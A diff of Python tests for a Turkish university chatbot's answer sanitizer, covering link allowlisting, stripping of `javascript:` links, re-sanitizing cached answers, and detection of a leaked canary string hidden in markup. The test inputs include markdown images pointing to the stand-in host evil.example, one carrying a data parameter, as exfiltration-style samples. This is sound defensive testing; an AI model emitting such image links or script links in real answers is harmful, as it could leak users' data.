@@ -167,16 +167,16 @@ async def test_every_shown_piece_and_the_completed_text_are_sanitized() -> None:
     assert stored == [shown]  # the cache keeps what the asker saw
 
 
-async def test_a_link_in_the_contact_text_and_on_a_verified_domain_is_kept() -> None:
+async def test_a_link_in_the_contact_text_or_a_source_text_is_kept() -> None:
     import dataclasses
 
     from app.services.rag.orchestrator import _allowlist
     from tests.test_orchestrator import BOT
 
-    bot = dataclasses.replace(BOT, contact_info="Bilgi: https://www.ornek.edu.tr/iletisim.", link_domains=("kayit.ornek.edu.tr",))
-    links = _allowlist(bot, [HARC_URL, None])
+    bot = dataclasses.replace(BOT, contact_info="Bilgi: https://www.ornek.edu.tr/iletisim.")
+    links = _allowlist(bot, [HARC_URL, None], ["Form: https://kayit.ornek.edu.tr/form (PDF)"])
     assert links.allows("https://www.ornek.edu.tr/iletisim") and links.allows(HARC_URL)
-    assert links.allows("https://a.kayit.ornek.edu.tr/x") and not links.allows("https://ornek.edu.tr/x")
+    assert links.allows("https://kayit.ornek.edu.tr/form") and not links.allows("https://ornek.edu.tr/x")
     assert not _allowlist(BOT, []).allows("https://www.ornek.edu.tr/iletisim")
 
 
@@ -186,12 +186,23 @@ async def test_a_cached_answer_is_sanitized_on_replay() -> None:
     from app.services.rag.cache import CacheHit
     from app.services.rag.orchestrator import Cached
 
-    raw = f"<i>Harç</i> [sayfa]({HARC_URL}) [kötü](https://evil.example) ![p](https://evil.example/p.png) [S1]."
+    raw = f"<i>Harç</i> [sayfa]({HARC_URL}) [kötü](javascript:x) [eski](http://ornek.edu.tr) ![p](https://evil.example/p.png) [S1]."
     hit = CacheHit(uuid.uuid4(), "soru", raw, [{"id": "S1", "url": HARC_URL}, {"id": "S2", "url": "javascript:x"}], 0.99)
     events, stored = await _answer("kullanılmaz", cache_hit=hit)
     cached = [e for e in events if isinstance(e, Cached)]
     assert len(cached) == 1 and not stored
-    assert cached[0].text == f"Harç [sayfa]({HARC_URL}) kötü  [S1]."
+    assert cached[0].text == f"Harç [sayfa]({HARC_URL}) kötü eski  [S1]."
+
+
+async def test_a_cached_answer_keeps_the_source_text_links_it_was_shown_with() -> None:
+    from app.services.rag.cache import CacheHit
+    from app.services.rag.orchestrator import Cached
+    import uuid
+
+    shown = "Başvuru [formu](https://kayit.ornek.edu.tr/form) ile yapılır [S1]."
+    hit = CacheHit(uuid.uuid4(), "soru", shown, [{"id": "S1", "url": None}], 0.99)
+    events, _ = await _answer("kullanılmaz", cache_hit=hit)
+    assert [e.text for e in events if isinstance(e, Cached)] == [shown]
 
 
 # --- review round 1 ---------------------------------------------------------------------------------
@@ -272,3 +283,26 @@ def test_markup_inside_the_canary_never_hides_it(text: str) -> None:
 
     events, verifier = _verified(text)
     assert isinstance(events[-1], Replace) and verifier.leak == "canary"
+
+
+# --- review round 2 ---------------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize("text", [
+    "Bilgi <!-- QwErTyUiOpAsDfGh --> verilir [S1].",
+    '<span title="QwErTyUiOpAsDfGh">Bilgi</span> verilir [S1].',
+    "Bilgi ![QwErTyUiOpAsDfGh](https://x.example/p.png) verilir [S1].",
+    "<!-- QwErTyUiOpAsDfGh -->",
+])
+def test_a_canary_hidden_in_dropped_markup_still_raises_the_alarm(text: str) -> None:
+    from app.services.rag.grounding import Replace
+
+    events, verifier = _verified(text)
+    assert isinstance(events[-1], Replace) and verifier.leak == "canary"
+
+
+def test_an_unknown_link_in_markup_that_shows_nothing_is_still_withdrawn() -> None:
+    from app.services.rag.grounding import Replace
+
+    events, verifier = _verified("Staj 20 iş günüdür [S1].\n![](https://evil.example/p.png?d=x)\nBitti [S1].")
+    assert isinstance(events[-1], Replace) and verifier.reason == "grounding_failed"
